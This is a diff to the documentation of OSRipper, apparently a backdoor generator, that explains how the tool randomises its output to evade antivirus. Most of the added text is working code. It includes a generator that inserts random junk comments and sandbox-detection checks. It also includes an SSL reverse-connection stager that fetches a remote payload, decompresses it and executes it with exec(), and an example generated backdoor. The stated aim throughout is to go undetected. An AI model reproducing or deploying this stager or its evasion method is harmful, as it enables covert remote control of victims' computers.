@@ -28,81 +28,153 @@ exec(zlib.decompress(base64.b64decode(d)),{'s':s})
 
 OSRipper uses this Code but makes it FUD. Our first step is critical in ensuring the uniqueness of the Backdoor. This is important because that way Antiviruses can not detect this with conventional methdods.
 ## Randomising
-When the user generates this Backdoor first of all 50 (commented) pseudorandomly generated lines will appear on top of the file. Due to the fact that there are 50 lines with 50 characters each it would be a mathematical phenomenon that 2 same Backdoors will ever be generated with this tool.
+
+Before showing the randomised code i would like to show the proccess of randomising it.
+
+```python
+## RandomVariables
+nonce1=secrets.randbelow(14)
+nonce2=secrets.randbelow(14)
+UltimateRandomNumberhigh = random.randint(15,30)
+UltimateRandomNumberlow=secrets.randbelow(nonce1)
+UltimateRandomNumberhigh2 = random.randint(15,30)
+UltimateRandomNumberlow2=secrets.randbelow(nonce2)
+sleeptime = secrets.randbelow(12)
+VariableRange = random.randint(8,22)
+VariableRange2 = random.randint(8,22)
+VariableRange3 = random.randint(8,22)
+RandomisationNum = random.randint(UltimateRandomNumberlow,UltimateRandomNumberhigh)
+RandomisationNum2 = random.randint(UltimateRandomNumberlow2,UltimateRandomNumberhigh2)
+c=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase) for i in range(int(VariableRange))))
+d=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase) for i in range(int(VariableRange2))))
+so=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase) for i in range(int(VariableRange))))
+s=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase) for i in range(int(VariableRange2))))
+l=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase) for i in range(int(VariableRange3))))
+dr=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase) for i in range(int(VariableRange3))))
+## jesus christ that was a LOT of random variables (and there are even more hidden away)
+```
+
+Now all of these have a purpose. They randomize variables, ranges of useless bloating code, the size structure of the backdoor and even other random numbers and/or strings (Yes the code is so random that the amount of randomness is random) ##Excuse my humour.
+
+
+Now this is the template which the variables are put into:
+```python
+
+        for i in range(int(RandomisationNum)):
+            a=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase + string.punctuation)for i in range(int(random.randint(0,17)))))
+            ina.write('#'+a+'\n')
+        b = '''
+from sandboxed import is_sandboxed
+import sys
+certainty = is_sandboxed(logging=False)
+if int(certainty)>0.5:
+    sys.exit()
+import zlib,base64,ssl,socket,struct,time
+'''
+        ina.write(b)
+        for i in range(int(RandomisationNum2)):
+            b3=(''.join(secrets.choice(string.ascii_uppercase + string.ascii_lowercase + string.punctuation)for i in range(int(random.randint(0,7)))))
+            ina.write('#'+b3+'\n')
+        b2 = '''
+for x in range(10):
+	try:
+		'''+so+'''=socket.socket(2,1)
+		'''+so+'''.connect(('''+c+''','''+d+'''))
+		'''+s+'''=ssl.wrap_socket('''+so+''')
+		break
+
+
+	except:
+		time.sleep('''+str(sleeptime)+''')
+
+
+'''+l+'''=struct.unpack('>I','''+s+'''.recv(4))[0]
+'''+dr+'''='''+s+'''.recv('''+l+''')
+while len('''+dr+''')<'''+l+''':
+	'''+dr+'''+='''+s+'''.recv('''+l+'''-len('''+dr+'''))
+exec(zlib.decompress(base64.b64decode('''+dr+''')),{'s':'''+s+'''})
+'''
+        ina.write(b2)
+
+
+
+```
+
 
 Our backdoor would look like this now:
-(Since v0.2.3 i have also started randomizing the variables like e.g. port and host)
+
+
 ```python
-port = 3131
+oFoEeCBkuGbMb = 3131
+TUnfjZTKed = "localhost"
+#QjX
+#U[Dz^x.X
+#AAuuTFS|H_)ff#
+#Y/RIOMJ!TQE(_pAa
+#{-hnk
+#>PQd&HAs\GHnel
+#p.u
+#yv]{a[H
+#VJp-@x'rw>Ij|
+#-MNuTM)u~dVP(=
+#NjM/
+#Z,Qfe
+#m!wPXuiq'q=:`
+#'`V
+#+?FR!CCeDYX&X
+#;E:BanP:l\.{h>j-f
+#:Z~
+#{MvUxf\[v)QcZP
+#s)r*
 
-hototo = "localhost"
-#Dx?XbCaL~JtGR=T::#yU-Dgj;Xe/>#M]iuZ(`]Hf:tobv^*Whu
-#\s#[dwKEm.pYmu;K+lUZ#!iDms#IwH!j,(k\i;fqA=YklzWf:n
-#K=^&#x:HgPEA:#XybEtE'SI:[l&+nb;y^'PI)YuFL}poa?WCE{
-#(sXnk]>NXFMT*acdWg.$Oz:dZ|wz)[s)d&|Hbn`Ozia)hl=Q$a
-#hG)U;ZIFuwt\{:B`y>di]j@K\f[Vv}A!"O;wrRoXgIU<J$k:qB
-##n)oisSTnd!XhyjB!ycZgc_x/Jkr{QEDBZQKT.eRr,GSrK!{^+
-#TA^iDq$;ExqZ&RV.*CEq`P!?p;^;Sq^)Lu^A&_S$VAO.H`ziZf
-#tYPX(>f#(ZHJgswuJKP`,mUIc`;/{vGB;ou+!|`,LBwJPzCs-@
-#yP<x,PuT!O;j+KrUR(ER>_M^cXcr|+d?UO`'(dGaB|,W,;g{g)
-#kl.yHPKh<G,&tFRt;"Fdbhim;_/l&PyfU@-K)jD`]L"*[C{GJY
-#=n`nv[meMqibyhsCPVB\uc[k|YR]gaV{GAiVQ!L!DcQ=iE.mQX
-#$I$!DC%ZOfja;UzzXrnFDvy'[j#INiN_hkt<Ow{<k-X%Wo\N#C
-#.~lHd+#"rwEEJ$wn_Ecsiiac}\Z^vKBCm[*I|)/WB<$mk&'InX
-#+rgFkIb%NRSha`xu=`l>^;E#+aR+%>`b.%})RT(=&<fxpnsd&P
-#LQUqHyUu$uMy*/uq?Ocowln=^A^)Fau'\m[co'OaqWM{v$qZ!d
-#**JZ\u^G\G/.]-Kjpj~magQoc+h#gaI<?H"C-OgGhS:kBqSdYR
-#AKLBb"*Ld<giStY|gR$%=V,^^U:gJajXZavZQw/iQ?G[BKr|wL
-#]\Z|sakU.(:YRs}v*iFnoEJqUhD#rwVOY^Zg#g}I^WC|z|B;Rp
-#lgYaHYLR`;I^vs,%VdLBl:>zdzRFHFkvS-=r*PHo>NXXX^t$u<
-#(,;GO)g*[>?Sr!K`nYyJM:dW%j:o):GiE}vB'$nQKW`=${h-+x
-#qK}@aGM,DUA>Y()V%N.)?FwPGuXidk+Uy.fDpMBUjvd'w\lx"P
-#uPbr+<#EVOQBNk{|p?#\Z{yUZH]`Co+!IDdat/L$R)o@DjWml{
-#Aa~I^rjrNAh/+X`L,MA_}I.VvpAoJE+!&FPNa"xxSq+^Js]m^b
-#h|LUV]e+xadmd@A<YFiZJ_/~A+"aM'n#j)oz=X@dJAZtQtxeJ[
-#n!vvKcb|v>|u<}]uRgn+\F@lEVaqI*{:~~-|e?HXy^'KLf(hNU
-#vmD\V-wOB:dxBK.C;\NSSNp,v<VOVkh|}ESz"K~!jtsRCEp^E-
-#rx`zdD^F=$X_Aykz"[f><.^\=/+.a$Tp*/EzAp`evgLsd{vVfO
-#]j@DozeC='g!]G`}i)BEs-]IOvGnQ?OJpEO\'IfCLLD~mOd]SB
-#?NazwiLAOSs~uM<Pl.Q\W'^E%ex}u<faD-/TzD'VWUdr$C&ucC
-#]_qx?XU,AN]<?/ZRh#+*r@mQG*@PM<\$+)dt\`P],U+pG,w"|z
-#fMf!xZ?Geo?PC/V'ZFgB{',A)giV=qOdo#?gktH^aRRtdI.iBz
-#u!SA,xI'>q}}~]HipRd(=@DtO#M\)*;E_CUA}`uyyRI@B.x'{F
-#JGUDA$^OOzTGI'yRo"H])Opjd]hxmlsWE$ej@bF;Oc<oCHknGo
-#Y]n~Utv~xnNJ_:DZ>cgXx`[b`,H+Yjh]J;|,KKEVp`rAE;e%#X
-#H.ToQ~Yp!RVEzjHxeG[C=RvrgmwgjJYf*e!v\d?<m=Uv~aVJfD
-#*}^_~qJNxy}z\v^}=o<q,I+S/pZMM^F~}R`KcrKSubVea~,Sh"
-#v`"_+tE$Js,;/D.q%cxo*/V,y`=HC\AQ^EWOFehhYgPv'@//]P
-#tQ/Xn-HcU|>hg"oJAuMQxUt}Ovws?{D+jvIR:wx=R-Bf*"PR=Z
-#q|R@;=tA)VSMO:[o[<v;XJ%Vb'%#@;lY<YkG!Ld.L,I^Za:cH]
-#qm(\zskg[BGrIQkO>MNF#?kuSg\TalCjI]c^ila'GkRYYygZ%F
-#wL|jjh:=\~~asR?rAQ\d(|DHTjEOs,G-J=*yz]VQLZTk"]kwQy
-#wB@'TCqlvNBYAb@j,(;ktr%M`IynS*ki}Fbc$ON>ULjO~<EmKM
-#Vn+,#~\^)_@TQsEu(tL'OL&V-_o^fuVByP)c>@RmpP[gJ%Zg]Q
-#jTBbQ[DGM~=:<M,'Ngp"rdg:E\o[>f-ws($yE`Z/V'xyy,s@{e
-#}zD*cc<*qXK[T{<I(s@_]{[~cWDCSl@XQgRaBISr?hqUUdwK.]
-#@P.\$rYs+.+RKFM~zjE%](S,bs$h%dpYhDq"o(M"C%*!?/H$O`
-#p#N@Mp#;VvwjG!N*m=uH%YzCLdlK>Le%sSFuR-mgX:|RI#~@r]
-#sFKmW$cBLu'RGABchml$!wdyh_nyI:g=V}poAlb:ip:XMr)sgw
-#YZJfa`}dWx+VTzW:aG-Xeb:Du+Dtjl>"|@U\LKK$Kg|gC.Hgl_
-#qJ>Rs$@\AOqWoB(>XzcY*qbyBvdpm),c\L>ME;clXm%eAP@%DC
-
-
+from sandboxed import is_sandboxed
+import sys
+certainty = is_sandboxed(logging=False)
+if int(certainty)>0.5:
+    sys.exit()
 import zlib,base64,ssl,socket,struct,time
+#SF
+#IdBUl
+#?|'D~e_
+#<eGx
+#:/+n.zu
+#!ELYc
+#n^;pe-J
+#+
+#j
+#mj\
+#-Ep'k
+#k>h
+#)]+&;
+#
+#EH#:
+#x`Lpqo
+#XX
+#@R;
+#
+#)Jw-br
+#jL@|CT
+#
+#'n+PV'd
 
 for x in range(10):
 	try:
-		so=socket.socket(2,1)
-		so.connect((hototo,port))
-		s=ssl.wrap_socket(so)
+		XhtdBOXRbZ=socket.socket(2,1)
+		XhtdBOXRbZ.connect((TUnfjZTKed,oFoEeCBkuGbMb))
+		WEzmuVHZePcTZ=ssl.wrap_socket(XhtdBOXRbZ)
 		break
+
+
 	except:
 		time.sleep(10)
-l=struct.unpack('>I',s.recv(4))[0]
-d=s.recv(l)
-while len(d)<l:
-	d+=s.recv(l-len(d))
-exec(zlib.decompress(base64.b64decode(d)),{'s':s})
+
+
+rkADKrpRQeEPQqdPzrx=struct.unpack('>I',WEzmuVHZePcTZ.recv(4))[0]
+byhBYCrScioOzxZowuO=WEzmuVHZePcTZ.recv(rkADKrpRQeEPQqdPzrx)
+while len(byhBYCrScioOzxZowuO)<rkADKrpRQeEPQqdPzrx:
+	byhBYCrScioOzxZowuO+=WEzmuVHZePcTZ.recv(rkADKrpRQeEPQqdPzrx-len(byhBYCrScioOzxZowuO))
+exec(zlib.decompress(base64.b64decode(byhBYCrScioOzxZowuO)),{'s':WEzmuVHZePcTZ})
+
 
 ```
 
